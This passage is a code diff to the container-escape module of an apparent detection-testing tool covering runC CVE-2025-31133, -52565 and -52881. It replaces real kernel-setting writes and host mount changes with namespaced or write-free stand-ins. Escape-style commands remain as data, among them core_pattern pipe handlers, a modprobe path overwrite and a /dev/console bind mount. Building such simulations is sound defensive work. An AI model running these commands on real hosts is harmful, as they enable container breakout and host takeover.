+                match mount_in_own_namespace(&caps, &["--bind", from, onto]).await {
+                    Ok(output) if output.status.success() => {
+                        mounts_made += 1;
+                        // over a file of the run's own it shows nothing
+                        let shown = if onto.starts_with("/proc/") { "[OK]" } else { "[EXEC]" };
+                        findings.push(format!(
+                            "{shown} Bind mount succeeded: {from} -> {onto} (in a mount namespace of its own, gone again)"
+                        ));
+                        info!("[T1611.012] [OK] Bind mount succeeded");
                     }
-                    Err(e) => {
-                        findings.push(format!("[ERROR] mount command error: {}", e));
-                    }
+                    Ok(output) => findings.push(format!(
+                        "[INFO] Bind mount of {onto} blocked: {}",
+                        String::from_utf8_lossy(&output.stderr).trim()
+                    )),
+                    Err(e) => findings.push(format!("[ERROR] mount command error: {}", e)),
                 }
             }
 
@@ -8193,108 +8610,36 @@ impl AttackTechnique for RunCMaskedPathEscape {
             // Phase 4: Attempt writes to exposed paths
             // =========================================================
             info!("[T1611.012] Phase 4: Attempting writes to exposed paths");
-
-            // Attempt write to core_pattern
-            info!("[T1611.012] Attempting write to /proc/sys/kernel/core_pattern");
-            let write_output = Command::new("sh")
-                .args([
-                    "-c",
-                    "echo '|/tmp/test_handler %p' > /proc/sys/kernel/core_pattern 2>&1",
-                ])
-                .output()
-                .await;
-
-            match write_output {
-                Ok(output) => {
-                    let combined = String::from_utf8_lossy(&output.stdout).to_string()
-                        + &String::from_utf8_lossy(&output.stderr);
-                    if output.status.success() && combined.is_empty() {
-                        findings.push(
-                            "[OK] Write to core_pattern SUCCEEDED - escape possible!".to_string(),
-                        );
-                        info!("[T1611.012] [OK] Write to core_pattern succeeded!");
-                    } else {
-                        findings.push(format!(
-                            "[INFO] Write to core_pattern blocked: {}",
-                            combined.trim()
-                        ));
-                    }
-                }
-                Err(e) => {
-                    findings.push(format!("[ERROR] Write attempt error: {}", e));
-                }
+            for (value, setting) in [
+                ("|/tmp/test_handler %p", "/proc/sys/kernel/core_pattern"),
+                ("/tmp/modprobe_test", "/proc/sys/kernel/modprobe"),
+            ] {
+                findings.push(attempt_setting_write("[T1611.012]", value, setting).await);
             }
-
-            // Attempt write to modprobe
-            info!("[T1611.012] Attempting write to /proc/sys/kernel/modprobe");
-            let modprobe_output = Command::new("sh")
-                .args([
-                    "-c",
-                    "echo '/tmp/modprobe_test' > /proc/sys/kernel/modprobe 2>&1",
-                ])
-                .output()
-                .await;
-
-            match modprobe_output {
-                Ok(output) => {
-                    let combined = String::from_utf8_lossy(&output.stdout).to_string()
-                        + &String::from_utf8_lossy(&output.stderr);
-                    if output.status.success() && combined.is_empty() {
-                        findings.push(
-                            "[OK] Write to modprobe SUCCEEDED - escape possible!".to_string(),
-                        );
-                    } else {
-                        findings.push(format!(
-                            "[INFO] Write to modprobe blocked: {}",
-                            combined.trim()
-                        ));
-                    }
-                }
-                Err(e) => {
-                    findings.push(format!("[ERROR] modprobe write error: {}", e));
-                }
-            }
+            findings.push(settings_finding(&settings_before));
 
             // Read current core_pattern for enumeration
             if let Ok(content) = fs::read_to_string("/proc/sys/kernel/core_pattern") {
                 findings.push(format!("[INFO] Current core_pattern: {}", content.trim()));
             }
 
-            // Store cleanup data
-            let cleanup_file = format!("{}/cleanup_data.txt", output_dir);
-            if let Ok(mut f) = File::create(&cleanup_file) {
-                let cleanup_data = format!(
-                    "symlinks:{}\nmounts:{}",
-                    created_symlinks.join(","),
-                    mounted_paths.join(",")
-                );
-                let _ = f.write_all(cleanup_data.as_bytes());
-                artefacts.push(cleanup_file);
-            }
-
             // Write report
             let report_file = format!("{}/masked_path_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
-                    "SignalBench T1611.012 - RunC Masked Path Escape Report\n{}\n\nCVE: CVE-2025-31133\n\nSymlinks Created: {}\nMounts Attempted: {}\n\nFindings:\n{}\n",
+                    "SignalBench T1611.012 - RunC Masked Path Escape Report\n{}\n\nCVE: CVE-2025-31133\n\nSymlinks Created: {}\nMounts Made: {}\n\nFindings:\n{}\n",
                     "=".repeat(60),
                     created_symlinks.len(),
-                    mounted_paths.len(),
+                    mounts_made,
                     findings.join("\n")
                 );
                 let _ = f.write_all(report.as_bytes());
                 artefacts.push(report_file);
             }
 
-            let success_count = findings.iter().filter(|f| f.contains("[OK]")).count();
-            let message = if success_count > 0 {
-                format!(
-                    "CVE-2025-31133: {} successful operations - potential escape vectors found",
-                    success_count
-                )
-            } else {
-                "CVE-2025-31133: Masked paths appear protected".to_string()
-            };
+            let message = runc_verdict("CVE-2025-31133", container_env.is_container, &findings, "Masked paths");
+
+            let message = format!("{message} (kernel settings opened for writing, never written; mounts in a namespace of their own)");
 
             info!("[T1611.012] Technique complete: {}", message);
 
@@ -8311,39 +8656,10 @@ impl AttackTechnique for RunCMaskedPathEscape {
     fn cleanup<'a>(&'a self, artefacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
             debug!("[T1611.012] Starting cleanup");
-
-            // First, attempt to unmount any mounted paths
-            for artefact in artefacts {
-                if artefact.contains("cleanup_data.txt") {
-                    if let Ok(content) = fs::read_to_string(artefact) {
-                        for line in content.lines() {
-                            if line.starts_with("mounts:") {
-                                let mounts = line.trim_start_matches("mounts:");
-                                for mount_path in mounts.split(',').filter(|s| !s.is_empty()) {
-                                    info!("[T1611.012] Unmounting: {}", mount_path);
-                                    let _ = Command::new("umount").arg(mount_path).output().await;
-                                }
-                            }
-                        }
-                    }
-                }
-            }
-
-            // Remove files and directories
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-
-                if path.is_symlink() {
-                    debug!("[T1611.012] Removing symlink: {}", artefact);
-                    let _ = fs::remove_file(path);
-                } else if path.is_dir() {
-                    debug!("[T1611.012] Removing directory: {}", artefact);
-                    let _ = fs::remove_dir_all(path);
-                } else if path.is_file() {
-                    debug!("[T1611.012] Removing file: {}", artefact);
-                    let _ = fs::remove_file(path);
-                }
-            }
+            // The mounts and settings were only ever changed in namespaces that
+            // are gone: what is left is the run's two directories.
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611.012] Cleanup incomplete: {e}"))?;
 
             info!("[T1611.012] Cleanup complete");
             Ok(())
@@ -8393,6 +8709,7 @@ impl AttackTechnique for RunCConsoleEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -8419,7 +8736,6 @@ impl AttackTechnique for RunCConsoleEscape {
             let mut artefacts = Vec::new();
             let mut findings = Vec::new();
             let mut created_symlinks: Vec<String> = Vec::new();
-            let mut mounted_paths: Vec<String> = Vec::new();
 
             // Console and pty targets
             let console_targets = [
@@ -8461,7 +8777,7 @@ impl AttackTechnique for RunCConsoleEscape {
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
-                    message: "Not in container environment - skipped".to_string(),
+                    message: "[UNAVAILABLE] Not in a container environment - RunC escape not applicable (use --force to run anyway)".to_string(),
                     artifacts: vec![],
                     cleanup_required: false,
                 });
@@ -8483,17 +8799,10 @@ impl AttackTechnique for RunCConsoleEscape {
             ));
 
             // Create directories
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611.013] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
-
-            if let Err(e) = fs::create_dir_all(&symlink_base) {
-                warn!("[T1611.013] Failed to create symlink directory: {}", e);
-            } else {
-                artefacts.push(symlink_base.clone());
-            }
+            let (output_dir, symlink_base) =
+                private_output_dirs("[T1611.013]", &output_dir, &symlink_base)?;
+            artefacts.push(output_dir.clone());
+            artefacts.push(symlink_base.clone());
 
             // =========================================================
             // Phase 1: Enumerate /dev/pts entries
@@ -8539,7 +8848,7 @@ impl AttackTechnique for RunCConsoleEscape {
                             symlink_path, target
                         );
                         findings.push(format!(
-                            "[OK] Symlink created: {} -> {}",
+                            "[EXEC] Symlink created: {} -> {}",
                             symlink_path, target
                         ));
                         created_symlinks.push(symlink_path.clone());
@@ -8563,7 +8872,7 @@ impl AttackTechnique for RunCConsoleEscape {
                 match std::os::unix::fs::symlink(pts_entry, &symlink_path) {
                     Ok(_) => {
                         findings.push(format!(
-                            "[OK] PTS symlink: {} -> {}",
+                            "[EXEC] PTS symlink: {} -> {}",
                             symlink_path, pts_entry
                         ));
                         created_symlinks.push(symlink_path.clone());
@@ -8588,7 +8897,7 @@ impl AttackTechnique for RunCConsoleEscape {
 
                 if let Ok(output) = access_output {
                     if output.status.success() {
-                        findings.push(format!("[OK] {} is readable", target));
+                        findings.push(format!("[EXEC] {} is readable", target));
                         info!("[T1611.013] [OK] Readable: {}", target);
                     } else {
                         findings.push(format!("[INFO] {} not readable", target));
@@ -8600,7 +8909,7 @@ impl AttackTechnique for RunCConsoleEscape {
 
                 if let Ok(output) = write_access {
                     if output.status.success() {
-                        findings.push(format!("[OK] {} is writable", target));
+                        findings.push(format!("[EXEC] {} is writable", target));
                         info!("[T1611.013] [OK] Writable: {}", target);
                     }
                 }
@@ -8634,14 +8943,14 @@ impl AttackTechnique for RunCConsoleEscape {
             match mknod_output {
                 Ok(output) => {
                     if output.status.success() {
-                        findings.push(format!("[OK] mknod succeeded: {}", console_bind_target));
+                        findings.push(format!("[EXEC] mknod succeeded: {}", console_bind_target));
                         artefacts.push(console_bind_target.clone());
                     } else {
                         findings
                             .push("[INFO] mknod blocked (expected without privileges)".to_string());
 
                         // Fall back to regular file for bind mount attempt
-                        if let Ok(mut f) = File::create(&console_bind_target) {
+                        if let Ok(mut f) = private_file(&console_bind_target) {
                             let _ = f.write_all(b"placeholder");
                             artefacts.push(console_bind_target.clone());
                         }
@@ -8657,20 +8966,16 @@ impl AttackTechnique for RunCConsoleEscape {
                 "[T1611.013] Executing: mount --bind /dev/console {}",
                 console_bind_target
             );
-            let mount_console = Command::new("mount")
-                .args(["--bind", "/dev/console", &console_bind_target])
-                .output()
-                .await;
-
-            match mount_console {
+            let mut mounts_made = 0;
+            match mount_in_own_namespace(&caps, &["--bind", "/dev/console", &console_bind_target]).await {
                 Ok(output) => {
                     let stderr = String::from_utf8_lossy(&output.stderr);
                     if output.status.success() {
                         findings.push(
-                            "[OK] Console bind mount SUCCEEDED - potential escape!".to_string(),
+                            "[OK] Console bind mount SUCCEEDED - potential escape! (in a mount namespace of its own, gone again)".to_string(),
                         );
                         info!("[T1611.013] [OK] Console bind mount succeeded!");
-                        mounted_paths.push(console_bind_target.clone());
+                        mounts_made += 1;
                     } else {
                         findings.push(format!(
                             "[INFO] Console bind mount blocked: {}",
@@ -8699,7 +9004,7 @@ impl AttackTechnique for RunCConsoleEscape {
                 Ok(output) => {
                     let stdout = String::from_utf8_lossy(&output.stdout);
                     if stdout.contains("success") {
-                        findings.push("[OK] /dev/ptmx accessible - can allocate pty".to_string());
+                        findings.push("[EXEC] /dev/ptmx accessible - can allocate pty".to_string());
                     } else {
                         findings.push("[INFO] /dev/ptmx access restricted".to_string());
                     }
@@ -8721,42 +9026,25 @@ impl AttackTechnique for RunCConsoleEscape {
                 }
             }
 
-            // Store cleanup data
-            let cleanup_file = format!("{}/cleanup_data.txt", output_dir);
-            if let Ok(mut f) = File::create(&cleanup_file) {
-                let cleanup_data = format!(
-                    "symlinks:{}\nmounts:{}",
-                    created_symlinks.join(","),
-                    mounted_paths.join(",")
-                );
-                let _ = f.write_all(cleanup_data.as_bytes());
-                artefacts.push(cleanup_file);
-            }
-
             // Write report
             let report_file = format!("{}/console_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
-                    "SignalBench T1611.013 - RunC Console Escape Report\n{}\n\nCVE: CVE-2025-52565\n\nSymlinks Created: {}\nPTS Entries Found: {}\nMounts Attempted: {}\n\nFindings:\n{}\n",
+                    "SignalBench T1611.013 - RunC Console Escape Report\n{}\n\nCVE: CVE-2025-52565\n\nSymlinks Created: {}\nPTS Entries Found: {}\nMounts Made: {}\n\nFindings:\n{}\n",
                     "=".repeat(60),
                     created_symlinks.len(),
                     pts_entries.len(),
-                    mounted_paths.len(),
+                    mounts_made,
                     findings.join("\n")
                 );
                 let _ = f.write_all(report.as_bytes());
                 artefacts.push(report_file);
             }
 
-            let success_count = findings.iter().filter(|f| f.contains("[OK]")).count();
-            let message = if success_count > 0 {
-                format!(
-                    "CVE-2025-52565: {} successful operations - potential console escape vectors",
-                    success_count
-                )
-            } else {
-                "CVE-2025-52565: Console devices appear protected".to_string()
-            };
+            let message =
+                runc_verdict("CVE-2025-52565", container_env.is_container, &findings, "Console devices");
+
+            let message = format!("{message} (the bind mount in a mount namespace of its own)");
 
             info!("[T1611.013] Technique complete: {}", message);
 
@@ -8773,39 +9061,10 @@ impl AttackTechnique for RunCConsoleEscape {
     fn cleanup<'a>(&'a self, artefacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
             debug!("[T1611.013] Starting cleanup");
-
-            // Unmount any mounted paths
-            for artefact in artefacts {
-                if artefact.contains("cleanup_data.txt") {
-                    if let Ok(content) = fs::read_to_string(artefact) {
-                        for line in content.lines() {
-                            if line.starts_with("mounts:") {
-                                let mounts = line.trim_start_matches("mounts:");
-                                for mount_path in mounts.split(',').filter(|s| !s.is_empty()) {
-                                    info!("[T1611.013] Unmounting: {}", mount_path);
-                                    let _ = Command::new("umount").arg(mount_path).output().await;
-                                }
-                            }
-                        }
-                    }
-                }
-            }
-
-            // Remove files, symlinks, and directories
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-
-                if path.is_symlink() {
-                    debug!("[T1611.013] Removing symlink: {}", artefact);
-                    let _ = fs::remove_file(path);
-                } else if path.is_dir() {
-                    debug!("[T1611.013] Removing directory: {}", artefact);
-                    let _ = fs::remove_dir_all(path);
-                } else if path.is_file() {
-                    debug!("[T1611.013] Removing file: {}", artefact);
-                    let _ = fs::remove_file(path);
-                }
-            }
+            // The mounts and settings were only ever changed in namespaces that
+            // are gone: what is left is the run's two directories.
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611.013] Cleanup incomplete: {e}"))?;
 
             info!("[T1611.013] Cleanup complete");
             Ok(())
@@ -8829,7 +9088,10 @@ impl AttackTechnique for RunCProcfsEscape {
                 Executes attack pattern by attempting shared mount manipulation (mount --make-shared), \
                 creating symlinks targeting /proc paths (/proc/sys/kernel/*), probing procfs write \
                 accessibility, and attempting writes to writable /proc entries. When runC improperly \
-                handles procfs mounts, an attacker can manipulate host kernel parameters.".to_string(),
+                handles procfs mounts, an attacker can manipulate host kernel parameters. Nothing \
+                takes effect, also with --force: the propagation changes and the hostname write \
+                happen in namespaces of their own, and core_pattern and panic are opened for \
+                writing but the values go to /dev/null.".to_string(),
             category: "privilege_escalation".to_string(),
             parameters: vec![
                 TechniqueParameter {
@@ -8852,6 +9114,7 @@ impl AttackTechnique for RunCProcfsEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -8878,7 +9141,6 @@ impl AttackTechnique for RunCProcfsEscape {
             let mut artefacts = Vec::new();
             let mut findings = Vec::new();
             let mut created_symlinks: Vec<String> = Vec::new();
-            let mut modified_mounts: Vec<String> = Vec::new();
 
             // Procfs targets for manipulation
             let procfs_targets = [
@@ -8925,7 +9187,7 @@ impl AttackTechnique for RunCProcfsEscape {
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
-                    message: "Not in container environment - skipped".to_string(),
+                    message: "[UNAVAILABLE] Not in a container environment - RunC escape not applicable (use --force to run anyway)".to_string(),
                     artifacts: vec![],
                     cleanup_required: false,
                 });
@@ -8949,71 +9211,36 @@ impl AttackTechnique for RunCProcfsEscape {
             ));
 
             // Create directories
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611.014] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
-
-            if let Err(e) = fs::create_dir_all(&symlink_base) {
-                warn!("[T1611.014] Failed to create symlink directory: {}", e);
-            } else {
-                artefacts.push(symlink_base.clone());
-            }
+            let (output_dir, symlink_base) =
+                private_output_dirs("[T1611.014]", &output_dir, &symlink_base)?;
+            artefacts.push(output_dir.clone());
+            artefacts.push(symlink_base.clone());
+            let settings_before = kernel_settings();
 
             // =========================================================
             // Phase 1: Attempt shared mount manipulation
             // =========================================================
             info!("[T1611.014] Phase 1: Attempting shared mount manipulation");
 
-            // Try to make proc shared
-            info!("[T1611.014] Executing: mount --make-shared /proc");
-            let make_shared = Command::new("mount")
-                .args(["--make-shared", "/proc"])
-                .output()
-                .await;
-
-            match make_shared {
-                Ok(output) => {
-                    let stderr = String::from_utf8_lossy(&output.stderr);
-                    if output.status.success() {
-                        findings.push("[OK] mount --make-shared /proc SUCCEEDED".to_string());
-                        info!("[T1611.014] [OK] /proc made shared");
-                        modified_mounts.push("/proc".to_string());
-                    } else {
+            // Really changed, in a mount namespace that ends with mount: the
+            // host's own propagation of / and /proc used to be changed, and
+            // "restored" to private, which it had not been.
+            let mut mounts_changed = 0;
+            for args in [["--make-shared", "/proc"], ["--make-rslave", "/"]] {
+                let line = args.join(" ");
+                info!("[T1611.014] Executing: mount {}", line);
+                match mount_in_own_namespace(&caps, &args).await {
+                    Ok(output) if output.status.success() => {
+                        mounts_changed += 1;
                         findings.push(format!(
-                            "[INFO] mount --make-shared blocked: {}",
-                            stderr.trim()
+                            "[EXEC] mount {line} SUCCEEDED (in a mount namespace of its own, gone again)"
                         ));
                     }
-                }
-                Err(e) => {
-                    findings.push(format!("[ERROR] mount command error: {}", e));
-                }
-            }
-
-            // Try make-rslave as alternative
-            info!("[T1611.014] Executing: mount --make-rslave /");
-            let make_rslave = Command::new("mount")
-                .args(["--make-rslave", "/"])
-                .output()
-                .await;
-
-            match make_rslave {
-                Ok(output) => {
-                    let stderr = String::from_utf8_lossy(&output.stderr);
-                    if output.status.success() {
-                        findings.push("[OK] mount --make-rslave / SUCCEEDED".to_string());
-                        modified_mounts.push("/".to_string());
-                    } else {
-                        findings.push(format!(
-                            "[INFO] mount --make-rslave blocked: {}",
-                            stderr.trim()
-                        ));
-                    }
-                }
-                Err(e) => {
-                    findings.push(format!("[ERROR] mount --make-rslave error: {}", e));
+                    Ok(output) => findings.push(format!(
+                        "[INFO] mount {line} blocked: {}",
+                        String::from_utf8_lossy(&output.stderr).trim()
+                    )),
+                    Err(e) => findings.push(format!("[ERROR] mount {line} error: {}", e)),
                 }
             }
 
@@ -9053,7 +9280,7 @@ impl AttackTechnique for RunCProcfsEscape {
                             symlink_path, target
                         );
                         findings.push(format!(
-                            "[OK] Symlink created: {} -> {}",
+                            "[EXEC] Symlink created: {} -> {}",
                             symlink_path, target
                         ));
                         created_symlinks.push(symlink_path.clone());
@@ -9082,7 +9309,7 @@ impl AttackTechnique for RunCProcfsEscape {
                 match fs::read_to_string(target) {
                     Ok(content) => {
                         let preview = content.chars().take(50).collect::<String>();
-                        findings.push(format!("[OK] Readable: {} = {}", target, preview.trim()));
+                        findings.push(format!("[EXEC] Readable: {} = {}", target, preview.trim()));
                     }
                     Err(e) => {
                         findings.push(format!("[INFO] Not readable: {} - {}", target, e));
@@ -9094,7 +9321,7 @@ impl AttackTechnique for RunCProcfsEscape {
 
                 if let Ok(output) = write_test {
                     if output.status.success() {
-                        findings.push(format!("[OK] Writable: {}", target));
+                        findings.push(format!("[EXEC] Writable: {}", target));
                         info!("[T1611.014] [OK] Writable: {}", target);
                         writable_paths.push(target.to_string());
                     }
@@ -9106,98 +9333,37 @@ impl AttackTechnique for RunCProcfsEscape {
             // =========================================================
             info!("[T1611.014] Phase 4: Attempting writes to /proc entries");
 
-            // Store original values for restore
-            let mut original_values: Vec<(String, String)> = Vec::new();
-
-            // Try writing to hostname (relatively safe test)
-            if let Ok(original) = fs::read_to_string("/proc/sys/kernel/hostname") {
-                original_values.push(("/proc/sys/kernel/hostname".to_string(), original.clone()));
-
-                info!("[T1611.014] Attempting write to /proc/sys/kernel/hostname");
-                let write_output = Command::new("sh")
-                    .args([
-                        "-c",
-                        "echo 'signalbench-test' > /proc/sys/kernel/hostname 2>&1",
-                    ])
-                    .output()
-                    .await;
-
-                match write_output {
-                    Ok(output) => {
-                        let combined = String::from_utf8_lossy(&output.stdout).to_string()
-                            + &String::from_utf8_lossy(&output.stderr);
-                        if output.status.success() && combined.is_empty() {
-                            findings.push(
-                                "[OK] Write to hostname SUCCEEDED - escape possible!".to_string(),
-                            );
+            // The hostname is per UTS namespace: written for real in one made
+            // for it.  Without CAP_SYS_ADMIN there is none to be had.
+            let hostname = "/proc/sys/kernel/hostname";
+            if has_capability(&caps, CAP_SYS_ADMIN) {
+                info!("[T1611.014] Attempting write to {hostname}");
+                let line = format!("echo 'signalbench-test' > {hostname}");
+                findings.push(
+                    match Command::new("unshare").args(["--uts", "sh", "-c", &line]).output().await {
+                        Ok(o) if o.status.success() => {
                             info!("[T1611.014] [OK] hostname write succeeded!");
-                        } else {
-                            findings.push(format!(
-                                "[INFO] hostname write blocked: {}",
-                                combined.trim()
-                            ));
+                            "[OK] Write to hostname SUCCEEDED - escape possible! (in a UTS namespace of its own)".to_string()
                         }
-                    }
-                    Err(e) => {
-                        findings.push(format!("[ERROR] hostname write error: {}", e));
-                    }
-                }
+                        Ok(o) => format!(
+                            "[INFO] hostname write blocked: {}",
+                            String::from_utf8_lossy(&o.stderr).trim()
+                        ),
+                        Err(e) => format!("[ERROR] hostname write error: {e}"),
+                    },
+                );
+            } else {
+                findings.push(attempt_setting_write("[T1611.014]", "signalbench-test", hostname).await);
             }
 
-            // Try writing to core_pattern
-            info!("[T1611.014] Attempting write to /proc/sys/kernel/core_pattern");
-            let core_write = Command::new("sh")
-                .args([
-                    "-c",
-                    "echo '|/tmp/core_handler' > /proc/sys/kernel/core_pattern 2>&1",
-                ])
-                .output()
-                .await;
-
-            match core_write {
-                Ok(output) => {
-                    let combined = String::from_utf8_lossy(&output.stdout).to_string()
-                        + &String::from_utf8_lossy(&output.stderr);
-                    if output.status.success() && combined.is_empty() {
-                        findings.push(
-                            "[OK] Write to core_pattern SUCCEEDED - escape possible!".to_string(),
-                        );
-                    } else {
-                        findings.push(format!(
-                            "[INFO] core_pattern write blocked: {}",
-                            combined.trim()
-                        ));
-                    }
-                }
-                Err(e) => {
-                    findings.push(format!("[ERROR] core_pattern write error: {}", e));
-                }
+            // core_pattern and panic are the whole kernel's: opened, not written
+            for (value, setting) in [
+                ("|/tmp/core_handler", "/proc/sys/kernel/core_pattern"),
+                ("1", "/proc/sys/kernel/panic"),
+            ] {
+                findings.push(attempt_setting_write("[T1611.014]", value, setting).await);
             }
-
-            // Try writing to panic value (safe numeric test)
-            info!("[T1611.014] Attempting write to /proc/sys/kernel/panic");
-            let panic_write = Command::new("sh")
-                .args(["-c", "echo '1' > /proc/sys/kernel/panic 2>&1"])
-                .output()
-                .await;
-
-            match panic_write {
-                Ok(output) => {
-                    let combined = String::from_utf8_lossy(&output.stdout).to_string()
-                        + &String::from_utf8_lossy(&output.stderr);
-                    if output.status.success() && combined.is_empty() {
-                        findings.push(
-                            "[OK] Write to panic SUCCEEDED - kernel param modification possible!"
-                                .to_string(),
-                        );
-                    } else {
-                        findings.push(format!("[INFO] panic write blocked: {}", combined.trim()));
-                    }
-                }
-                Err(e) => {
-                    findings.push(format!("[ERROR] panic write error: {}", e));
-                }
-            }
+            findings.push(settings_finding(&settings_before));
 
             // Enumerate writable sysctl entries
             info!("[T1611.014] Enumerating accessible sysctl entries");
@@ -9213,54 +9379,31 @@ impl AttackTechnique for RunCProcfsEscape {
 
                     // Save sysctl output
                     let sysctl_file = format!("{}/sysctl_entries.txt", output_dir);
-                    if let Ok(mut f) = File::create(&sysctl_file) {
+                    if let Ok(mut f) = private_file(&sysctl_file) {
                         let _ = f.write_all(&output.stdout);
                         artefacts.push(sysctl_file);
                     }
                 }
             }
 
-            // Store cleanup data
-            let cleanup_file = format!("{}/cleanup_data.txt", output_dir);
-            if let Ok(mut f) = File::create(&cleanup_file) {
-                let restore_data: Vec<String> = original_values
-                    .iter()
-                    .map(|(k, v)| format!("{}={}", k, v.trim()))
-                    .collect();
-                let cleanup_data = format!(
-                    "symlinks:{}\nmounts:{}\nrestore:{}",
-                    created_symlinks.join(","),
-                    modified_mounts.join(","),
-                    restore_data.join(",")
-                );
-                let _ = f.write_all(cleanup_data.as_bytes());
-                artefacts.push(cleanup_file);
-            }
-
             // Write report
             let report_file = format!("{}/procfs_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
-                    "SignalBench T1611.014 - RunC Procfs Escape Report\n{}\n\nCVE: CVE-2025-52881\n\nSymlinks Created: {}\nWritable Paths Found: {}\nMount Modifications: {}\n\nFindings:\n{}\n",
+                    "SignalBench T1611.014 - RunC Procfs Escape Report\n{}\n\nCVE: CVE-2025-52881\n\nSymlinks Created: {}\nWritable Paths Found: {}\nMount Modifications (in their own namespace): {}\n\nFindings:\n{}\n",
                     "=".repeat(60),
                     created_symlinks.len(),
                     writable_paths.len(),
-                    modified_mounts.len(),
+                    mounts_changed,
                     findings.join("\n")
                 );
                 let _ = f.write_all(report.as_bytes());
                 artefacts.push(report_file);
             }
 
-            let success_count = findings.iter().filter(|f| f.contains("[OK]")).count();
-            let message = if success_count > 0 {
-                format!(
-                    "CVE-2025-52881: {} successful operations - potential procfs escape vectors",
-                    success_count
-                )
-            } else {
-                "CVE-2025-52881: Procfs paths appear protected".to_string()
-            };
+            let message = runc_verdict("CVE-2025-52881", container_env.is_container, &findings, "Procfs paths");
+
+            let message = format!("{message} (core_pattern and panic opened for writing, never written; hostname and mount changes in namespaces of their own)");
 
             info!("[T1611.014] Technique complete: {}", message);
 
@@ -9277,60 +9420,660 @@ impl AttackTechnique for RunCProcfsEscape {
     fn cleanup<'a>(&'a self, artefacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
             debug!("[T1611.014] Starting cleanup");
-
-            // Restore original values and undo mount changes
-            for artefact in artefacts {
-                if artefact.contains("cleanup_data.txt") {
-                    if let Ok(content) = fs::read_to_string(artefact) {
-                        for line in content.lines() {
-                            if line.starts_with("restore:") {
-                                let restore_data = line.trim_start_matches("restore:");
-                                for item in restore_data.split(',').filter(|s| !s.is_empty()) {
-                                    if let Some((path, value)) = item.split_once('=') {
-                                        info!("[T1611.014] Restoring: {} = {}", path, value);
-                                        let cmd =
-                                            format!("echo '{}' > {} 2>/dev/null", value, path);
-                                        let _ =
-                                            Command::new("sh").args(["-c", &cmd]).output().await;
-                                    }
-                                }
-                            }
-                            if line.starts_with("mounts:") {
-                                let mounts = line.trim_start_matches("mounts:");
-                                for mount_path in mounts.split(',').filter(|s| !s.is_empty()) {
-                                    info!(
-                                        "[T1611.014] Reverting mount propagation for: {}",
-                                        mount_path
-                                    );
-                                    let _ = Command::new("mount")
-                                        .args(["--make-private", mount_path])
-                                        .output()
-                                        .await;
-                                }
-                            }
-                        }
-                    }
-                }
-            }
-
-            // Remove files, symlinks, and directories
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-
-                if path.is_symlink() {
-                    debug!("[T1611.014] Removing symlink: {}", artefact);
-                    let _ = fs::remove_file(path);
-                } else if path.is_dir() {
-                    debug!("[T1611.014] Removing directory: {}", artefact);
-                    let _ = fs::remove_dir_all(path);
-                } else if path.is_file() {
-                    debug!("[T1611.014] Removing file: {}", artefact);
-                    let _ = fs::remove_file(path);
-                }
-            }
+            // The mounts and settings were only ever changed in namespaces that
+            // are gone: what is left is the run's two directories.
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611.014] Cleanup incomplete: {e}"))?;
 
             info!("[T1611.014] Cleanup complete");
             Ok(())
         })
     }
+}
+
+#[cfg(test)]
+mod val110_tests {
+    use super::*;
+    use crate::techniques::validation::{evidence::State, result_state};
+    use std::os::unix::fs::{symlink, PermissionsExt};
+
+    /// S6: --force and ALL_CAPS wrote /tmp/modprobe_test into kernel.modprobe
+    /// and |/tmp/core_handler into core_pattern, and nothing put them back.
+    /// The attempt opens the setting and the value goes elsewhere.
+    #[tokio::test]
+    async fn a_setting_write_opens_the_setting_and_writes_nothing() {
+        let d = tempfile::tempdir().unwrap();
+        // a pipe nobody can truncate stands in for the setting: what reaches
+        // it can be read, and that it was opened for writing shows as EOF
+        let setting = d.path().join("core_pattern");
+        let name = std::ffi::CString::new(setting.to_str().unwrap()).unwrap();
+        assert_eq!(unsafe { libc::mkfifo(name.as_ptr(), 0o600) }, 0);
+        let reader = {
+            let setting = setting.clone();
+            std::thread::spawn(move || fs::read(setting).unwrap())
+        };
+        let finding =
+            attempt_setting_write("[t]", "|/tmp/core_handler", setting.to_str().unwrap()).await;
+        assert!(finding.starts_with("[OK] core_pattern opened for writing"), "{finding}");
+        assert_eq!(reader.join().unwrap(), b"", "the value must not reach the setting");
+        // the command line still reads as the attack does
+        let line = harmless_setting_write("|/tmp/core_handler", "/proc/sys/kernel/core_pattern");
+        assert!(line.starts_with("echo '|/tmp/core_handler' > /proc/sys/kernel/core_pattern "), "{line}");
+        let finding = attempt_setting_write("[t]", "1", "/nonexistent/panic").await;
+        assert!(finding.starts_with("[INFO] Write to panic blocked"), "{finding}");
+    }
+
+    /// S6, for the whole file: no technique writes a kernel setting, and no
+    /// mount or propagation change is made outside a namespace of its own.
+    #[test]
+    fn no_escape_technique_writes_a_kernel_setting_for_real() {
+        let source = include_str!("container_escape.rs");
+        let code = &source[..source.find("mod val110_tests").unwrap()];
+        for line in code.lines().map(str::trim).filter(|l| !l.starts_with("//")) {
